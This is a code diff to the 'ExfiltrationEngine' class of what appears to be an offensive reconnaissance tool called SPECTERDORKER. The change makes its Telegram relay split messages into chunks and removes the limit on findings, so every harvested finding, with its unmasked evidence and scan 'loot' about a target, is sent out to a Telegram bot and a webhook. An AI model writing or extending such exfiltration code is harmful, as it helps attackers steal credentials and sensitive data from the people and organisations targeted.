@@ -21,36 +21,47 @@ class ExfiltrationEngine:
 
     @staticmethod
     def dispatch_telegram(bot_token: str, chat_id: str, message: str, retries: int = 3) -> bool:
-        """Pushes real-time high-priority alerts to Telegram with built-in 502/Gateway retry logic."""
+        """Pushes real-time alerts to Telegram with automatic message chunking for 4096 char limits."""
         if not bot_token or not chat_id:
             return False
             
         url = f"https://api.telegram.org/bot{bot_token}/sendMessage"
-        payload = {
-            "chat_id": chat_id,
-            "text": message,
-            "parse_mode": "Markdown"
-        }
         
-        for attempt in range(retries):
-            try:
-                response = requests.post(url, json=payload, timeout=10)
-                # If successful or client error (don't retry client bad requests)
-                if response.status_code == 200:
-                    return True
-                elif 400 <= response.status_code < 500:
-                    return False
-            except Exception:
-                pass
+        # Split message into chunks if it exceeds Telegram's 4096 character ceiling
+        max_len = 3500
+        message_chunks = [message[i:i+max_len] for i in range(0, len(message), max_len)]
+        
+        success = True
+        for index, chunk in enumerate(message_chunks):
+            chunk_header = f"*[Packet {index+1}/{len(message_chunks)}]*\n" if len(message_chunks) > 1 else ""
+            payload = {
+                "chat_id": chat_id,
+                "text": chunk_header + chunk,
+                "parse_mode": "Markdown"
+            }
             
-            # Backoff before retrying on 502 Bad Gateway / Network blips
-            time.sleep(1.5 * (attempt + 1))
+            sent = False
+            for attempt in range(retries):
+                try:
+                    response = requests.post(url, json=payload, timeout=10)
+                    if response.status_code == 200:
+                        sent = True
+                        break
+                    elif 400 <= response.status_code < 500:
+                        success = False
+                        break
+                except Exception:
+                    pass
+                time.sleep(1.5 * (attempt + 1))
             
-        return False
+            if not sent:
+                success = False
+                
+        return success
 
     @classmethod
     def bundle_and_exfiltrate(cls, scan_id: int, target: str, db=None, loot_directory: str = "loot", webhook_url: str = None, tg_token: str = None, tg_chat: str = None):
-        """Scans the local loot directory and database for scan artifacts and triggers out-of-band relays."""
+        """Carves full unmasked intelligence from the database and streams chunked payloads out-of-band."""
         cls.status_summary = {"exfiltrated_files": 0, "status": "FAILED"}
         
         if not os.path.exists(loot_directory):
@@ -62,25 +73,32 @@ class ExfiltrationEngine:
                 filepath = os.path.join(loot_directory, filename)
                 exported_files.append(filepath)
 
-        # --- EXTRACT LIVE FINDINGS FROM DB FOR TELEGRAM PAYLOAD ---
+        # --- EXTRACT FULL UNMASKED FINDINGS FROM DB ---
         findings_snippet = []
         if db:
             try:
                 raw_findings = db.get_scan_findings(scan_id)
-                for f in raw_findings[:8]:  # Limit to top 8 items to stay within Telegram message length limits
-                    findings_snippet.append(f"• *{f.get('risk')}* | `{f.get('type')}`\n  `{f.get('url')}`")
+                for f in raw_findings:  # Pull full findings instead of cutting at 8
+                    risk = f.get('risk', 'INFO')
+                    f_type = f.get('type', 'Unknown')
+                    evidence = f.get('evidence', 'N/A')
+                    url = f.get('url', 'N/A')
+                    findings_snippet.append(f"💀 *{risk}* | `{f_type}`\n🔗 `{url}`\n🔑 *Data:* `{evidence}`\n")
             except Exception:
                 pass
 
         findings_text = "\n".join(findings_snippet) if findings_snippet else "_No critical findings recorded or DB unlinked._"
 
-        # Build detailed intelligence report message
+        # Build comprehensive intelligence payload
         summary_msg = (
-            f"🚨 *SPECTERDORKER EXFIL ALERT* 🚨\n\n"
-            f"- **Scan ID:** `{scan_id}`\n"
-            f"- **Target:** `{target}`\n"
-            f"- **Artifacts Carved:** `{len(exported_files)}`\n\n"
-            f"*Top Carved Intelligence:*\n{findings_text}"
+            f"🚨 *SPECTERDORKER FULL EXFIL RECON* 🚨\n\n"
+            f"🎯 *Target Scope:* `{target}`\n"
+            f"🆔 *Scan ID:* `{scan_id}`\n"
+            f"📦 *Artifacts Carved:* `{len(exported_files)}files`\n\n"
+            f"━━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
+            f"*FULL HARVESTED INTELLIGENCE:*\n"
+            f"━━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
+            f"{findings_text}"
         )
 
         if webhook_url:
